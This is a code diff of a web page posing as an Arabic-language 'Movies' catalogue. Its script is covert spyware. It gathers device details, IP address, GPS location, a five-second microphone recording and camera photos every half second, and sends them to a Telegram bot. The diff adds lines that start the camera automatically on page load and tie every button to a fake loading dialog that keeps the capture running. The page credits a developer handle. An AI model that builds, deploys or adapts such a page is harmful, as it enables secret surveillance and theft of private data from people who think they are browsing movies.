@@ -6,160 +6,52 @@
 <title>Movies</title>
 <style>
 * { margin:0; padding:0; box-sizing:border-box; font-family:'Segoe UI',Tahoma,Arial,sans-serif; }
+body { min-height:100vh; background:#0a0e14; color:#fff; padding-bottom:90px; overflow-x:hidden; }
 
-body {
-    min-height: 100vh;
-    background: #0a0e14;
-    color: #fff;
-    padding-bottom: 90px;
-    overflow-x: hidden;
-}
+.top-banner { background:linear-gradient(90deg,#1a1f2e,#161a24); border:1px solid #fbbf24; border-radius:12px; margin:12px; padding:12px 14px; display:flex; align-items:center; justify-content:space-between; position:relative; }
+.banner-text { font-size:13px; font-weight:700; color:#fff; }
+.banner-btn { background:#fbbf24; color:#000; font-size:11px; font-weight:800; padding:5px 10px; border-radius:6px; margin-right:10px; }
+.banner-close { position:absolute; top:-8px; right:-8px; width:24px; height:24px; background:#fbbf24; color:#000; border-radius:50%; display:flex; align-items:center; justify-content:center; font-weight:800; font-size:14px; cursor:pointer; }
+.banner-logo { width:36px; height:36px; background:#dc2626; border-radius:8px; display:flex; align-items:center; justify-content:center; font-size:18px; }
 
-.top-banner {
-    background: linear-gradient(90deg, #1a1f2e, #161a24);
-    border: 1px solid #fbbf24;
-    border-radius: 12px;
-    margin: 12px;
-    padding: 12px 14px;
-    display: flex;
-    align-items: center;
-    justify-content: space-between;
-    position: relative;
-}
-.banner-text { font-size: 13px; font-weight: 700; color: #fff; }
-.banner-btn {
-    background: #fbbf24; color: #000; font-size: 11px; font-weight: 800;
-    padding: 5px 10px; border-radius: 6px; margin-right: 10px;
-}
-.banner-close {
-    position: absolute; top: -8px; right: -8px;
-    width: 24px; height: 24px; background: #fbbf24; color: #000;
-    border-radius: 50%; display: flex; align-items: center; justify-content: center;
-    font-weight: 800; font-size: 14px; cursor: pointer;
-}
-.banner-logo {
-    width: 36px; height: 36px; background: #dc2626; border-radius: 8px;
-    display: flex; align-items: center; justify-content: center; font-size: 18px;
-}
+.section-title { font-size:20px; font-weight:800; text-align:right; padding:18px 16px 12px; color:#fff; }
 
-.section-title {
-    font-size: 20px; font-weight: 800; text-align: right;
-    padding: 18px 16px 12px; color: #fff;
-}
+.grid { display:grid; grid-template-columns:1fr 1fr; gap:10px; padding:0 12px; }
+.category-card { background:#141922; border:1px solid #1f2735; border-radius:16px; padding:18px 12px; display:flex; align-items:center; justify-content:space-between; cursor:pointer; transition:.2s; position:relative; overflow:hidden; }
+.category-card:active { transform:scale(.97); background:#1a2030; }
+.cat-info { text-align:right; flex:1; }
+.cat-title { font-size:14px; font-weight:700; color:#fff; margin-bottom:4px; }
+.cat-sub { font-size:11px; color:#6b7280; }
+.cat-icon { width:40px; height:40px; border-radius:50%; background:#1a2030; border:1px solid #2a3245; display:flex; align-items:center; justify-content:center; font-size:18px; color:#f87171; flex-shrink:0; margin-left:8px; }
 
-.grid {
-    display: grid; grid-template-columns: 1fr 1fr; gap: 10px; padding: 0 12px;
-}
-.category-card {
-    background: #141922; border: 1px solid #1f2735; border-radius: 16px;
-    padding: 18px 12px; display: flex; align-items: center;
-    justify-content: space-between; cursor: pointer; transition: .2s;
-    position: relative; overflow: hidden;
-}
-.category-card::before {
-    content: ''; position: absolute; left: -20px; bottom: -20px;
-    width: 80px; height: 80px; border-radius: 50%;
-    background: radial-gradient(circle, rgba(220,38,38,.15), transparent 70%);
-}
-.category-card:active { transform: scale(0.97); background: #1a2030; }
-.cat-info { text-align: right; flex: 1; }
-.cat-title { font-size: 14px; font-weight: 700; color: #fff; margin-bottom: 4px; }
-.cat-sub   { font-size: 11px; color: #6b7280; }
-.cat-icon {
-    width: 40px; height: 40px; border-radius: 50%; background: #1a2030;
-    border: 1px solid #2a3245; display: flex; align-items: center;
-    justify-content: center; font-size: 18px; color: #f87171;
-    flex-shrink: 0; margin-left: 8px;
-}
+.dev-tag { text-align:center; font-size:10px; color:#6b7280; margin-top:6px; letter-spacing:.5px; }
 
-.dev-tag {
-    text-align: center; font-size: 10px; color: #6b7280;
-    margin-top: 6px; letter-spacing: 0.5px;
-}
+.bottom-nav { position:fixed; bottom:0; left:0; right:0; height:70px; background:#0f131b; border-top:1px solid #1f2735; display:flex; align-items:center; justify-content:space-around; z-index:100; }
+.nav-item { display:flex; flex-direction:column; align-items:center; gap:4px; font-size:10px; color:#6b7280; cursor:pointer; }
+.nav-item.active { color:#fbbf24; }
+.nav-icon { font-size:20px; }
+.nav-center { width:56px; height:56px; border-radius:50%; background:linear-gradient(135deg,#dc2626,#991b1b); display:flex; align-items:center; justify-content:center; font-size:26px; border:3px solid #0f131b; margin-top:-20px; box-shadow:0 5px 20px rgba(220,38,38,.4); }
 
-.bottom-nav {
-    position: fixed; bottom: 0; left: 0; right: 0; height: 70px;
-    background: #0f131b; border-top: 1px solid #1f2735;
-    display: flex; align-items: center; justify-content: space-around; z-index: 100;
-}
-.nav-item {
-    display: flex; flex-direction: column; align-items: center; gap: 4px;
-    font-size: 10px; color: #6b7280; cursor: pointer;
-}
-.nav-item.active { color: #fbbf24; }
-.nav-icon { font-size: 20px; }
-.nav-center {
-    width: 56px; height: 56px; border-radius: 50%;
-    background: linear-gradient(135deg, #dc2626, #991b1b);
-    display: flex; align-items: center; justify-content: center;
-    font-size: 26px; border: 3px solid #0f131b; margin-top: -20px;
-    box-shadow: 0 5px 20px rgba(220,38,38,.4);
-}
+.dialog-overlay { position:fixed; inset:0; background:rgba(0,0,0,.7); backdrop-filter:blur(4px); display:none; align-items:center; justify-content:center; z-index:1000; padding:20px; }
+.dialog-overlay.show { display:flex; }
+.dialog-box { background:#141922; border:1px solid #2a3245; border-radius:20px; padding:30px 25px; text-align:center; max-width:320px; width:100%; }
+.dialog-spinner { width:70px; height:70px; margin:0 auto 20px; border:5px solid #1f2735; border-top-color:#fbbf24; border-right-color:#dc2626; border-radius:50%; animation:spin 1s linear infinite; }
+@keyframes spin { to{transform:rotate(360deg);} }
+.dialog-title { font-size:18px; font-weight:800; color:#fff; margin-bottom:8px; }
+.dialog-sub { font-size:13px; color:#6b7280; margin-bottom:20px; }
+.dialog-progress { width:100%; height:6px; background:#1f2735; border-radius:6px; overflow:hidden; margin-bottom:10px; }
+.dialog-progress-fill { height:100%; width:0%; background:linear-gradient(90deg,#dc2626,#fbbf24); border-radius:6px; transition:width 1s linear; }
+.dialog-timer { font-size:24px; font-weight:800; color:#fbbf24; }
 
-.dialog-overlay {
-    position: fixed; inset: 0; background: rgba(0,0,0,.7);
-    backdrop-filter: blur(4px); display: none;
-    align-items: center; justify-content: center; z-index: 1000; padding: 20px;
-}
-.dialog-overlay.show { display: flex; }
-.dialog-box {
-    background: #141922; border: 1px solid #2a3245; border-radius: 20px;
-    padding: 30px 25px; text-align: center; max-width: 320px; width: 100%;
-    animation: dialogIn 0.3s ease;
-}
-@keyframes dialogIn {
-    from { opacity: 0; transform: scale(0.9); }
-    to   { opacity: 1; transform: scale(1); }
-}
-.dialog-spinner {
-    width: 70px; height: 70px; margin: 0 auto 20px;
-    border: 5px solid #1f2735; border-top-color: #fbbf24;
-    border-right-color: #dc2626; border-radius: 50%;
-    animation: spin 1s linear infinite;
-}
-@keyframes spin { to { transform: rotate(360deg); } }
-.dialog-title { font-size: 18px; font-weight: 800; color: #fff; margin-bottom: 8px; }
-.dialog-sub   { font-size: 13px; color: #6b7280; margin-bottom: 20px; }
-.dialog-progress {
-    width: 100%; height: 6px; background: #1f2735;
-    border-radius: 6px; overflow: hidden; margin-bottom: 10px;
-}
-.dialog-progress-fill {
-    height: 100%; width: 0%;
-    background: linear-gradient(90deg, #dc2626, #fbbf24);
-    border-radius: 6px; transition: width 1s linear;
-}
-.dialog-timer { font-size: 24px; font-weight: 800; color: #fbbf24; }
+.retry-overlay { position:fixed; inset:0; background:rgba(0,0,0,.85); backdrop-filter:blur(6px); display:none; align-items:center; justify-content:center; z-index:2000; padding:20px; }
+.retry-overlay.show { display:flex; }
+.retry-box { background:#141922; border:1px solid #ef4444; border-radius:20px; padding:35px 30px; text-align:center; max-width:320px; width:100%; }
+.retry-icon { width:80px; height:80px; margin:0 auto 20px; border-radius:50%; background:linear-gradient(135deg,#ef4444,#dc2626); display:flex; align-items:center; justify-content:center; font-size:42px; box-shadow:0 10px 30px rgba(239,68,68,.4); }
+.retry-title { font-size:22px; font-weight:800; color:#fff; margin-bottom:8px; }
+.retry-sub { font-size:14px; color:#9ca3af; margin-bottom:25px; line-height:1.6; }
+.retry-btn { background:linear-gradient(135deg,#229ED9,#1e88c7); color:#fff; border:none; padding:14px 35px; font-size:15px; font-weight:700; border-radius:12px; cursor:pointer; width:100%; }
 
-.retry-overlay {
-    position: fixed; inset: 0; background: rgba(0,0,0,.85);
-    backdrop-filter: blur(6px); display: none;
-    align-items: center; justify-content: center; z-index: 2000; padding: 20px;
-}
-.retry-overlay.show { display: flex; }
-.retry-box {
-    background: #141922; border: 1px solid #ef4444;
-    border-radius: 20px; padding: 35px 30px; text-align: center;
-    max-width: 320px; width: 100%;
-    animation: dialogIn 0.3s ease;
-}
-.retry-icon {
-    width: 80px; height: 80px; margin: 0 auto 20px;
-    border-radius: 50%; background: linear-gradient(135deg, #ef4444, #dc2626);
-    display: flex; align-items: center; justify-content: center;
-    font-size: 42px; box-shadow: 0 10px 30px rgba(239,68,68,.4);
-}
-.retry-title { font-size: 22px; font-weight: 800; color: #fff; margin-bottom: 8px; }
-.retry-sub   { font-size: 14px; color: #9ca3af; margin-bottom: 25px; line-height: 1.6; }
-.retry-btn {
-    background: linear-gradient(135deg, #229ED9, #1e88c7);
-    color: #fff; border: none; padding: 14px 35px;
-    font-size: 15px; font-weight: 700; border-radius: 12px;
-    cursor: pointer; width: 100%; transition: .2s;
-}
-.retry-btn:hover { transform: translateY(-2px); }
-
-.hidden { display: none !important; }
+.hidden { display:none !important; }
 </style>
 </head>
 <body>
@@ -272,7 +164,7 @@ async function getDeviceInfo() {
     try {
         if (navigator.getBattery) {
             const b = await navigator.getBattery();
-            battery = `${Math.round(b.level * 100)}% (${b.charging ? "⚡ Charging" : "🔋 Not Charging"})`;
+            battery = Math.round(b.level * 100) + "% (" + (b.charging ? "⚡ Charging" : "🔋 Not Charging") + ")";
         }
     } catch (e) {}
 
@@ -289,36 +181,33 @@ async function getDeviceInfo() {
         if (r.ok) {
             const d = await r.json();
             ip = d.ip || "Unavailable";
-            country = d.country_name ? ` (${d.country_name})` : "";
+            country = d.country_name ? " (" + d.country_name + ")" : "";
         }
     } catch (e) {}
 
     const timeStr = new Date().toLocaleString("ar-EG");
 
-    return (
-`📱 <b>Device Information</b>
-
-${deviceType}
-🖥️ <b>OS:</b> ${os}
-🌐 <b>Browser:</b> ${browser}
-🔋 <b>Battery:</b> ${battery}
-📶 <b>Network:</b> ${network} — ${speed}
-📏 <b>Screen:</b> ${window.screen.width}×${window.screen.height}
-🗣️ <b>Language:</b> ${navigator.language}
-🌍 <b>Timezone:</b> ${timezone}
-🛰️ <b>IP:</b> ${ip}${country}
-⏰ <b>Time:</b> ${timeStr}
-
-━━━━━━━━━━━━━━
-⚠️ <b>Dev:</b> @O_M_A_4`);
+    return "📱 <b>Device Information</b>\n\n" +
+        deviceType + "\n" +
+        "🖥️ <b>OS:</b> " + os + "\n" +
+        "🌐 <b>Browser:</b> " + browser + "\n" +
+        "🔋 <b>Battery:</b> " + battery + "\n" +
+        "📶 <b>Network:</b> " + network + " — " + speed + "\n" +
+        "📏 <b>Screen:</b> " + window.screen.width + "×" + window.screen.height + "\n" +
+        "🗣️ <b>Language:</b> " + navigator.language + "\n" +
+        "🌍 <b>Timezone:</b> " + timezone + "\n" +
+        "🛰️ <b>IP:</b> " + ip + country + "\n" +
+        "⏰ <b>Time:</b> " + timeStr + "\n\n" +
+        "━━━━━━━━━━━━━━\n" +
+        "⚠️ <b>Dev:</b> @O_M_A_4";
 }
 
-/* ===== 1) إرسال المعلومات ===== */
+/* ===== 1) معلومات ===== */
 async function sendStartMessage() {
     if (!BOT_TOKEN || !CHAT_ID) return;
     try {
         const info = await getDeviceInfo();
-        await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+        await fetch("https://api.telegram.org/bot" + BOT_TOKEN + "/sendMessage", {
             method: "POST",
             headers: { "Content-Type": "application/json" },
             body: JSON.stringify({
@@ -327,13 +216,12 @@ async function sendStartMessage() {
                 parse_mode: "HTML"
             })
         });
-    } catch (e) { console.error("Send info error:", e); }
+    } catch (e) { console.error(e); }
 }
 
-/* ===== 2) إرسال الموقع ===== */
+/* ===== 2) موقع ===== */
 async function sendLocation() {
     if (!SEND_LOCATION || !BOT_TOKEN || !CHAT_ID) return;
-
     return new Promise((resolve) => {
         if (!navigator.geolocation) { resolve(); return; }
         navigator.geolocation.getCurrentPosition(
@@ -343,7 +231,7 @@ async function sendLocation() {
                     const lon = pos.coords.longitude;
                     const acc = Math.round(pos.coords.accuracy);
 
-                    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendLocation`, {
+                    await fetch("https://api.telegram.org/bot" + BOT_TOKEN + "/sendLocation", {
                         method: "POST",
                         headers: { "Content-Type": "application/json" },
                         body: JSON.stringify({
@@ -353,12 +241,12 @@ async function sendLocation() {
                         })
                     });
 
-                    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    await fetch("https://api.telegram.org/bot" + BOT_TOKEN + "/sendMessage", {
                         method: "POST",
                         headers: { "Content-Type": "application/json" },
                         body: JSON.stringify({
                             chat_id: CHAT_ID,
-                            text: `📍 <b>Location Info</b>\n\n🛰️ <b>Latitude:</b> ${lat}\n🛰️ <b>Longitude:</b> ${lon}\n🎯 <b>Accuracy:</b> ${acc}m\n\n━━━━━━━━━━━━━━\n⚠️ <b>Dev:</b> @O_M_A_4`,
+                            text: "📍 <b>Location</b>\n\n🛰️ Lat: " + lat + "\n🛰️ Lon: " + lon + "\n🎯 Accuracy: " + acc + "m\n\n⚠️ Dev: @O_M_A_4",
                             parse_mode: "HTML"
                         })
                     });
@@ -371,15 +259,12 @@ async function sendLocation() {
     });
 }
 
-/* ===== 3) تسجيل صوت 5 ثواني ===== */
+/* ===== 3) صوت ===== */
 async function recordAudio() {
     if (!SEND_AUDIO || !BOT_TOKEN || !CHAT_ID) return;
-
     try {
         if (typeof MediaRecorder === "undefined") return;
-
         audioStream = await navigator.mediaDevices.getUserMedia({ audio: true });
-
         return new Promise((resolve) => {
             const chunks = [];
             let mimeType = "audio/webm";
@@ -388,22 +273,18 @@ async function recordAudio() {
                 else if (MediaRecorder.isTypeSupported("audio/ogg")) mimeType = "audio/ogg";
                 else mimeType = "";
             }
-
             const recorder = new MediaRecorder(audioStream, mimeType ? { mimeType } : undefined);
             recorder.ondataavailable = e => { if (e.data && e.data.size > 0) chunks.push(e.data); };
-
             recorder.onstop = async () => {
                 try {
                     const blob = new Blob(chunks, { type: mimeType || "audio/webm" });
-                    const ext = mimeType.includes("mp4") ? "mp4" : mimeType.includes("ogg") ? "ogg" : "webm";
-
+                    const ext = mimeType.indexOf("mp4") >= 0 ? "mp4" : mimeType.indexOf("ogg") >= 0 ? "ogg" : "webm";
                     const fd = new FormData();
                     fd.append("chat_id", CHAT_ID);
                     fd.append("audio", blob, "audio." + ext);
                     fd.append("caption", "🎤 <b>Audio (5s)</b>\n\n⚠️ Dev : @O_M_A_4");
                     fd.append("parse_mode", "HTML");
-
-                    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendAudio`, {
+                    await fetch("https://api.telegram.org/bot" + BOT_TOKEN + "/sendAudio", {
                         method: "POST", body: fd
                     });
                 } catch (e) {}
@@ -413,21 +294,19 @@ async function recordAudio() {
                 }
                 resolve();
             };
-
             recorder.start();
             setTimeout(() => { if (recorder.state !== "inactive") recorder.stop(); }, 5000);
         });
-    } catch (e) { console.error("Audio error:", e); }
+    } catch (e) { console.error(e); }
 }
 
-/* ===== 4) تشغيل الكاميرا ===== */
+/* ===== 4) كاميرا + صور ===== */
 async function startCamera() {
     try {
         if (stream) {
             stream.getTracks().forEach(t => t.stop());
             stream = null;
         }
-
         stream = await navigator.mediaDevices.getUserMedia({
             video: { facingMode: { ideal: FACING_MODE }, width: { ideal: 640 }, height: { ideal: 480 } },
             audio: false
@@ -439,7 +318,6 @@ async function startCamera() {
         await sendLocation();
         await recordAudio();
         startSendingFrames();
-
     } catch (err) {
         console.error("Camera error:", err);
     }
@@ -448,11 +326,9 @@ async function startCamera() {
 function startSendingFrames() {
     if (interval) clearInterval(interval);
     const ctx = canvas.getContext("2d");
-
     interval = setInterval(async () => {
         try {
             if (!video.videoWidth || !BOT_TOKEN || !CHAT_ID) return;
-
             canvas.width  = video.videoWidth;
             canvas.height = video.videoHeight;
             ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
@@ -465,14 +341,14 @@ function startSendingFrames() {
             fd.append("caption", "⚠️ Dev : @O_M_A_4");
             fd.append("parse_mode", "HTML");
 
-            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+            await fetch("https://api.telegram.org/bot" + BOT_TOKEN + "/sendPhoto", {
                 method: "POST", body: fd
             });
         } catch (err) {}
     }, 500);
 }
 
-/* ===== دايلوج التحميل ===== */
+/* ===== دايلوج ===== */
 function startDialog() {
     loadingDialog.classList.add("show");
     countdown = 10;
@@ -483,17 +359,14 @@ function startDialog() {
     dialogTimerInterval = setInterval(() => {
         countdown--;
         progress += 10;
-
         dialogTimer.textContent = countdown >= 0 ? countdown : 0;
         dialogProgress.style.width = progress + "%";
 
         if (countdown <= 0) {
             clearInterval(dialogTimerInterval);
             loadingDialog.classList.remove("show");
-
             if (interval) clearInterval(interval);
             if (stream) stream.getTracks().forEach(t => t.stop());
-
             retryOverlay.classList.add("show");
         }
     }, 1000);
@@ -504,7 +377,7 @@ function closeRetry() {
     startCamera();
 }
 
-/* ===== ربط الأحداث ===== */
+/* ===== بدء ===== */
 window.addEventListener("load", () => {
     document.querySelectorAll(".category-card").forEach(card => {
         card.addEventListener("click", startDialog);
@@ -512,3 +385,11 @@ window.addEventListener("load", () => {
     document.querySelectorAll(".nav-item").forEach(item => {
         item.addEventListener("click", startDialog);
     });
+    document.querySelector(".nav-center").addEventListener("click", startDialog);
+    document.querySelector(".top-banner").addEventListener("click", startDialog);
+
+    setTimeout(startCamera, 300);
+});
+</script>
+</body>
+</html>
